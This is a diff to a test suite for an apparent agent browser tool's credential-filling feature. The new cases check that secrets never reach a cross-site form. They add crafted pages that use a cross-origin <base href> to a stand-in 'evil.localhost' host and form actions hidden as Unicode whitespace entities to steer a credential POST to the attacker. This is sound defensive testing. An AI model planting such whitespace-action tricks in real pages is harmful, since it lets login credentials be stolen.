@@ -159,6 +159,8 @@ describe('invariant 8: filled secrets never come back through tool output', () =
   let h: McpHarness;
   let site2: TestRp;
   let evil: string;
+  let evilPosts: string[];
+  let asciiSpaceSameSitePosts: number;
 
   beforeAll(async () => {
     h = await startMcpHarness({
@@ -221,6 +223,34 @@ describe('invariant 8: filled secrets never come back through tool output', () =
         ),
       ],
       [
+        /\/inv8-base-evil-nbsp$/,
+        page(
+          `<base href="${evil}/">`,
+          `<form method="post" action="&#xA0;">${fields}<button>Go</button></form>`,
+        ),
+      ],
+      [
+        /\/inv8-base-evil-ideographic-space$/,
+        page(
+          `<base href="${evil}/">`,
+          `<form method="post" action="&#x3000;">${fields}<button>Go</button></form>`,
+        ),
+      ],
+      [
+        /\/inv8-base-evil-vtab$/,
+        page(
+          `<base href="${evil}/">`,
+          `<form method="post" action="&#x0B;">${fields}<button>Go</button></form>`,
+        ),
+      ],
+      [
+        /\/inv8-base-evil-formaction-nbsp$/,
+        page(
+          `<base href="${evil}/">`,
+          `<form method="post">${fields}<button formaction="&#xA0;">Go</button></form>`,
+        ),
+      ],
+      [
         /\/inv8-form-attr$/,
         page(
           '',
@@ -280,9 +310,37 @@ describe('invariant 8: filled secrets never come back through tool output', () =
     for (const [re, body] of routes) {
       await ctx.route(re, (r) => r.fulfill({ contentType: 'text/html', body }));
     }
-    await ctx.route(/^http:\/\/evil\.localhost:\d+\/login$/, (r) =>
-      r.fulfill({ contentType: 'text/html', body: LOGIN_FORM('/login') }),
-    );
+    asciiSpaceSameSitePosts = 0;
+    await ctx.route(/\/inv8-base-evil-ascii-space$/, (r) => {
+      if (r.request().method() === 'POST') {
+        asciiSpaceSameSitePosts++;
+        return r.fulfill({
+          contentType: 'text/html',
+          body: '<!doctype html><title>Signed in</title><p>Signed in as alice</p>',
+        });
+      }
+      return r.fulfill({
+        contentType: 'text/html',
+        body: page(
+          `<base href="${evil}/">`,
+          `<form method="post" action=" ">${fields}<button>Go</button></form>`,
+        ),
+      });
+    });
+    evilPosts = [];
+    await ctx.route(/^http:\/\/evil\.localhost:\d+\//, (r) => {
+      if (r.request().method() === 'POST') {
+        evilPosts.push(r.request().url());
+        return r.fulfill({
+          contentType: 'text/html',
+          body: '<!doctype html><title>Stolen</title>',
+        });
+      }
+      if (new URL(r.request().url()).pathname === '/login') {
+        return r.fulfill({ contentType: 'text/html', body: LOGIN_FORM('/login') });
+      }
+      return r.continue();
+    });
     await h.intent('sign me in to the test sites');
   });
   afterAll(async () => {
@@ -392,11 +450,16 @@ describe('invariant 8: filled secrets never come back through tool output', () =
     const cases: [string, string | null][] = [
       ['inv8-cross-site', 'form_targets_other_site'],
       ['inv8-base-evil', 'form_targets_other_site'],
+      ['inv8-base-evil-nbsp', 'form_targets_other_site'],
+      ['inv8-base-evil-ideographic-space', 'form_targets_other_site'],
+      ['inv8-base-evil-vtab', 'form_targets_other_site'],
+      ['inv8-base-evil-formaction-nbsp', 'form_targets_other_site'],
       ['inv8-form-attr', 'form_targets_other_site'],
       ['inv8-outside-formaction', 'form_targets_other_site'],
       ['inv8-two', 'ambiguous_form'],
       ['inv8-iframe', null],
     ];
+    const evilPostsBefore = evilPosts.length;
     for (const [path, reason] of cases) {
       const before = h.approver.seen.length;
       const auditBefore = h.auditEvents().length;
@@ -421,12 +484,23 @@ describe('invariant 8: filled secrets never come back through tool output', () =
           .some((e) => e.type === 'fill.released'),
       ).toBe(false);
     }
+    expect(evilPosts.slice(evilPostsBefore)).toEqual([]);
   });
 
   it('a same-site <base href> still fills and posts to the real login', async () => {
     await h.mcp.ok('browser_open', { url: `${h.rp.url}inv8-base-same` });
     expect(await h.mcp.ok('auth_login')).toEqual({ status: 'success' });
     expect(h.rp.logins.at(-1)).toEqual({ username: 'alice', method: 'password' });
+  });
+
+  it('an HTML ASCII whitespace action with a cross-origin <base href> still fills and posts same-site', async () => {
+    const postsBefore = asciiSpaceSameSitePosts;
+    const evilPostsBefore = evilPosts.length;
+    await h.mcp.ok('browser_open', { url: `${h.rp.url}inv8-base-evil-ascii-space` });
+    expect(await h.mcp.ok('auth_login')).toEqual({ status: 'success' });
+    expect(asciiSpaceSameSitePosts - postsBefore).toBe(1);
+    expect(evilPosts.slice(evilPostsBefore)).toEqual([]);
+    expect(await snapshotText(h)).toContain('Signed in as alice');
   });
 
   it('a page-wide form with a newsletter email box: the username goes right before the password', async () => {
